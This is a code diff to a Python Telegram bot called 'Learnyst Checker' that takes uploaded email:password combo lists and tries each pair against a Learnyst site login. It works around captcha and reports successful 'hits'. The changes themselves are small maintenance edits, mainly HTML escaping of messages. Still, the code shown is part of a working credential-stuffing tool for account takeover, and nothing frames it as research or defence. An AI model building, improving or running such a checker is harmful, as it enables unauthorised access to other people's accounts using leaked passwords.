@@ -1,4 +1,4 @@
-import os, asyncio, logging, io, time, uuid, threading
+import os, asyncio, logging, io, time, uuid, threading, html as _html
 from concurrent.futures import ThreadPoolExecutor
 from dotenv import load_dotenv
 from telegram import Update
@@ -50,7 +50,7 @@ def get_rtoken():
 def check_one(email, password):
     rtoken, err = get_rtoken()
     if err:
-        log.warning("CAPTCHA_ERR %s: %s", email, err)      # ← surfaces the real reason
+        log.warning("CAPTCHA_ERR %s: %s", email, err)
         return {"email": email, "status": "captcha_err", "reason": err}
     res = lc.do_login(email, password, SITE_CFG["school_id"], rtoken, str(uuid.uuid4()),
                       None, 30, False, SITE_URL.rstrip("/"), SITE_URL)
@@ -72,7 +72,7 @@ async def cmd_start(update: Update, context: ContextTypes.DEFAULT_TYPE):
     await update.message.reply_text(
         "<b>Learnyst Checker (free captcha)</b>\n\n"
         "Send a <code>combos.txt</code> (email:password per line).\n"
-        f"captcha: <code>{CAPTCHA_SERVICE}</code> · site: <code>{SITE_URL}</code>\n"
+        f"captcha: <code>{CAPTCHA_SERVICE}</code> · site: <code>{_html.escape(SITE_URL)}</code>\n"
         "⚠️ browser mode = 1 thread, ~5s/combo\n"
         "🩺 /diagnose to test captcha · 🛑 /stop to halt.",
         parse_mode=ParseMode.HTML)
@@ -90,13 +90,11 @@ async def cmd_diagnose(update: Update, context: ContextTypes.DEFAULT_TYPE):
     try:
         t, e = await asyncio.to_thread(get_rtoken)
         if t:
-            await msg.edit_text(f"✅ captcha OK\ntoken: <code>{t[:40]}...</code>",
-                                parse_mode=ParseMode.HTML)
+            await msg.edit_text(f"✅ captcha OK\ntoken: {t[:40]}...")
         else:
-            await msg.edit_text(f"❌ captcha FAIL\n<code>{e}</code>", parse_mode=ParseMode.HTML)
+            await msg.edit_text(f"❌ captcha FAIL\n{e}")
     except Exception as ex:
-        await msg.edit_text(f"❌ diagnostic error\n<code>{repr(ex)[:400]}</code>",
-                            parse_mode=ParseMode.HTML)
+        await msg.edit_text(f"❌ diagnostic error\n{repr(ex)[:400]}")
 
 
 async def on_document(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -179,11 +177,13 @@ async def run_batch(update: Update, context: ContextTypes.DEFAULT_TYPE, combos):
     context.user_data["running"] = False
     hits = [r for r in results if r["status"] == "hit"]
     errs = [r for r in results if r["status"] == "captcha_err"]
+    tail = ""
+    if errs:
+        tail = "\n\n<i>last captcha err: %s</i>" % _html.escape(errs[-1]["reason"][:120])
     await context.bot.edit_message_text(
         chat_id=chat_id, message_id=status.message_id,
         text=(f"✅ done · {len(results)} checked\n"
-              f"💎 hit {len(hits)} · ❌ bad {state['bad']} · ⚠️ err {state['err']}"
-              + (f"\n\n<i>last captcha err: {errs[-1]['reason'][:120]}</i>" if errs else "")),
+              f"💎 hit {len(hits)} · ❌ bad {state['bad']} · ⚠️ err {state['err']}" + tail),
         parse_mode=ParseMode.HTML)
 
     if hits:
